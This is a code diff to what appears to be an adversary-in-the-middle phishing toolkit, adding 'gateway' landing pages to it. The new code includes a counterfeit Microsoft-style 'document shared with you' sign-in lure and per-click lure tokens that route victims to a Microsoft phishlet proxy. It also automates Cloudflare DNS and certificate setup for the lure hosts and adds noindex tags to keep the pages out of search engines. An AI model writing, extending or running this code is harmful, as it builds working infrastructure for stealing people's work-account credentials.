@@ -18,6 +18,54 @@ try { const el = require('electron'); shell = (el && el.shell) || null; } catch 
 
 const { openDb } = require('./db');
 const { PhishletLoader, loadFile } = require('./phishlets/loader');
+
+// Generic Cloudflare API call, used only for gateway DNS. Throws on any non-2xx
+// so the caller can surface the reason (a 403 means the token lacks the scope).
+function cfApi(token, method, path, body) {
+  return new Promise((resolve, reject) => {
+    const payload = body ? JSON.stringify(body) : null;
+    const req = https.request({
+      host: 'api.cloudflare.com',
+      path: `/client/v4${path}`,
+      method,
+      headers: {
+        authorization: `Bearer ${token}`,
+        'content-type': 'application/json',
+        ...(payload ? { 'content-length': Buffer.byteLength(payload) } : {})
+      }
+    }, (res) => {
+      let text = '';
+      res.on('data', (c) => { text += c; });
+      res.on('end', () => {
+        let parsed = {};
+        try { parsed = JSON.parse(text); } catch (err) { /* non-JSON */ }
+        if (res.statusCode === 200 || res.statusCode === 201) return resolve(parsed);
+        const msg = (parsed.errors && parsed.errors[0] && parsed.errors[0].message) || `HTTP ${res.statusCode}`;
+        reject(new Error(msg));
+      });
+    });
+    req.on('error', reject);
+    if (payload) req.write(payload);
+    req.end();
+  });
+}
+
+function publicIp() {
+  return fetch('https://api.ipify.org').then((r) => r.text()).then((t) => t.trim());
+}
+
+// Used when a gateway is created without a template: a plain, honest hand-off.
+const BLANK_GATEWAY_HTML = `<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1"><title>Shared document</title>
+<style>body{margin:0;min-height:100dvh;display:grid;place-items:center;background:#f3f2f1;
+font:16px/1.5 "Segoe UI",system-ui,sans-serif;color:#201f1e}
+.box{background:#fff;border:1px solid #e1dfdd;border-radius:8px;padding:34px;max-width:26rem;text-align:center;
+box-shadow:0 8px 28px rgba(0,0,0,.08)}h1{font-size:19px;margin:0 0 8px}p{margin:0 0 20px;color:#605e5c;font-size:14px}
+button{font:inherit;font-weight:600;color:#fff;background:#0078d4;border:0;border-radius:4px;padding:10px 22px;cursor:pointer}</style>
+</head><body><div class="box"><h1>A document has been shared with you</h1>
+<p>Sign in with your work account to open it.</p>
+<button id="btnDownload" onclick="window.__LURE_GO && window.__LURE_GO(window.__LURE_DEST)">Open document</button>
+</div><script>window.__LURE_CFG={"enc":"","hide":false}</script></body></html>`;
 const { ProxyServer, compilePhishlet } = require('./proxy/server');
 const { mapHost } = require('./proxy/rewrite');
 const { Cloak, LureStore } = require('./proxy/cloak');
@@ -156,6 +204,8 @@ class Engine extends EventEmitter {
       // in-flight logins finish and new victims bounce to the cover.
       burnState: () => this.burnMeta(),
       pauseState: () => this._paused,
+      gatewayFor: (host) => this.gatewayForHost(host),
+      gatewayRender: (gw) => this.gatewayRender(gw),
       phishlets: loaded,
       log: (type, detail) => this.emit('log', { type, ...detail }),
       onCapture: (capture) => this.onCapture(capture),
@@ -822,6 +872,151 @@ class Engine extends EventEmitter {
       req.on('error', reject);
       req.end();
     });
+  }
+
+  // ------------------------------------------------------------------ gateways
+
+  gatewayPublicUrl(gw) {
+    return `https://${gw.host}/`;
+  }
+
+  listGateways() {
+    return this.db.listGateways().map((g) => ({
+      id: g.id, name: g.name, host: g.host, destMode: g.dest_mode, destUrl: g.dest_url,
+      ttlMs: g.ttl_ms, active: !!g.active, hits: g.hits, createdAt: g.created_at,
+      url: this.gatewayPublicUrl(g)
+    }));
+  }
+
+  createGateway({ name, host, templateId, destMode = 'auto', destUrl = '', ttlMs = 0 } = {}) {
+    host = String(host || '').trim().toLowerCase();
+    if (!host || !/^[a-z0-9.-]+\.[a-z]{2,}$/.test(host)) throw new Error('a host like go.example.com is required');
+    if (this.db.gatewayForHost(host) || this.db.listGateways().some((g) => g.host === host)) {
+      throw new Error(`${host} is already a gateway`);
+    }
+    const tpl = templateId ? this.db.getTemplate(templateId) : null;
+    return this.db.addGateway({
+      id: crypto.randomUUID(),
+      name: name || host,
+      host,
+      html: tpl ? tpl.html : BLANK_GATEWAY_HTML,
+      destMode,
+      destUrl,
+      ttlMs
+    });
+  }
+
+  updateGateway(id, patch = {}) {
+    const gw = this.db.getGateway(id);
+    if (!gw) throw new Error('unknown gateway');
+    const next = {};
+    if (patch.name != null) next.name = String(patch.name);
+    if (patch.html != null) next.html = String(patch.html);
+    if (patch.destMode != null) next.dest_mode = patch.destMode === 'fixed' ? 'fixed' : 'auto';
+    if (patch.destUrl != null) next.dest_url = String(patch.destUrl) || null;
+    if (patch.ttlMs != null) next.ttl_ms = Math.max(0, Number(patch.ttlMs) || 0);
+    if (patch.active != null) next.active = !!patch.active;
+    return this.db.updateGateway(id, next);
+  }
+
+  deleteGateway(id) {
+    this.db.deleteGateway(id);
+  }
+
+  // Move a gateway onto another host. The page and destination are kept; DNS and
+  // a cert are best-effort (the operator may need to add them by hand when the
+  // Cloudflare token has no scope on that zone).
+  async moveGateway(id, host) {
+    const gw = this.db.getGateway(id);
+    if (!gw) throw new Error('unknown gateway');
+    host = String(host || '').trim().toLowerCase();
+    if (!host) throw new Error('new host required');
+    const clash = this.db.listGateways().find((g) => g.host === host && g.id !== id);
+    if (clash) throw new Error(`${host} already belongs to ${clash.name}`);
+    this.db.updateGateway(id, { host });
+    const notes = [];
+    try { await this.ensureGatewayDns(host); notes.push('dns: record ensured'); }
+    catch (err) { notes.push(`dns: ${err.message}`); }
+    try { await this.issueCert({ domain: host, challenge: 'dns-01', altNames: [host] }); notes.push('cert: issued'); }
+    catch (err) { notes.push(`cert: ${err.message}`); }
+    return { gateway: this.db.getGateway(id), notes };
+  }
+
+  // Point <host> at this box through Cloudflare (proxied). Uses the same token as
+  // everything else; a 403 means the token has no scope on that zone.
+  async ensureGatewayDns(host) {
+    const token = process.env.SABLE_CF_TOKEN || process.env.AITM_CF_TOKEN || this.setup.get().cfToken;
+    if (!token) throw new Error('no Cloudflare token');
+    const zoneName = host.split('.').slice(-2).join('.');
+    const zone = await cfApi(token, 'GET', `/zones?name=${encodeURIComponent(zoneName)}`);
+    const zid = zone.result && zone.result[0] && zone.result[0].id;
+    if (!zid) throw new Error(`zone ${zoneName} not in this Cloudflare account`);
+    const ip = this.publicIp || (await publicIp());
+    this.publicIp = ip;
+    const rec = await cfApi(token, 'GET', `/zones/${zid}/dns_records?name=${encodeURIComponent(host)}`);
+    if (rec.result && rec.result.length) {
+      await cfApi(token, 'PATCH', `/zones/${zid}/dns_records/${rec.result[0].id}`, { content: ip, proxied: true });
+      return;
+    }
+    await cfApi(token, 'POST', `/zones/${zid}/dns_records`, { type: 'A', name: host, content: ip, proxied: true, ttl: 1 });
+  }
+
+  listTemplates() { return this.db.listTemplates(); }
+  getTemplate(id) { return this.db.getTemplate(id); }
+  addTemplate({ name, html } = {}) {
+    if (!html) throw new Error('template html required');
+    return this.db.addTemplate({ id: crypto.randomUUID(), name: name || 'template', html });
+  }
+  deleteTemplate(id) { this.db.deleteTemplate(id); }
+
+  gatewayForHost(host) { return this.db.gatewayForHost(host); }
+
+  // Build the page for one visit. The destination is minted fresh here, so a
+  // burn never invalidates mail that is already out: the token is created when
+  // the victim clicks, not when the mail was sent.
+  gatewayPage(gw) {
+    const ttl = Number(gw.ttl_ms) || 300000;
+    let dest;
+    if (gw.dest_mode === 'fixed' && gw.dest_url) {
+      dest = String(gw.dest_url);
+    } else {
+      const primary = this.primaryHost('microsoft');
+      const lure = this.createLure({ phishlet: 'microsoft', path: '/', label: `gw:${gw.name}`, ttlMs: ttl });
+      dest = `https://${primary}/?l=${lure.token}`;
+    }
+    const enc = Buffer.from(dest, 'utf8').toString('base64');
+    let html = String(gw.html || BLANK_GATEWAY_HTML);
+
+    // The template ships a literal `enc`; replace it so every config path agrees.
+    html = html.replace(/("enc"\s*:\s*")[^"]*(")/, `$1${enc}$2`);
+
+    // Hardening + the destination override, applied at render so the stored
+    // template stays clean.
+    const head = [];
+    if (!/<meta[^>]+name=["']robots/i.test(html)) head.push('<meta name="robots" content="noindex,nofollow">');
+    if (!/<link[^>]+rel=["'](?:icon|shortcut icon)/i.test(html)) head.push('<link rel="icon" href="/favicon.ico">');
+    if (head.length) html = html.replace(/<head(\s[^>]*)?>/i, (m) => m + head.join(''));
+
+    const safeDest = JSON.stringify(dest);
+    const tail = `<script>(function(){try{
+window.__LURE_DEST=${safeDest};
+if(typeof window.__LURE_LINK==="function")window.__LURE_LINK=function(){return window.__LURE_DEST};
+if(window.__LURE_CFG)window.__LURE_CFG.enc=${JSON.stringify(enc)};
+var t=document.getElementById("linkTimer");if(t){var rem=${Math.round(ttl / 1000)};
+var f=function(s){var m=Math.floor(s/60),x=s%60;return m+":"+(x<10?"0"+x:x)};
+t.textContent=f(rem);setInterval(function(){if(rem>0)rem--;t.textContent=f(rem)},1000)}
+}catch(e){}})();</script>
+<noscript><p style="text-align:center;font:14px system-ui,sans-serif;padding:12px">
+This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}">${dest.replace(/</g, '&lt;')}</a>.</p></noscript>`;
+    html = html.replace(/<\/body>/i, `${tail}</body>`);
+    return { html, dest };
+  }
+
+  // Resolve a fixed destination that itself contains {{LURE}} into a real lure.
+  gatewayRender(gw) {
+    const page = this.gatewayPage(gw);
+    this.db.bumpGatewayHit(gw.id);
+    return page;
   }
 
   // Resolve a phishlet's `live_target` (an ORIGIN url like
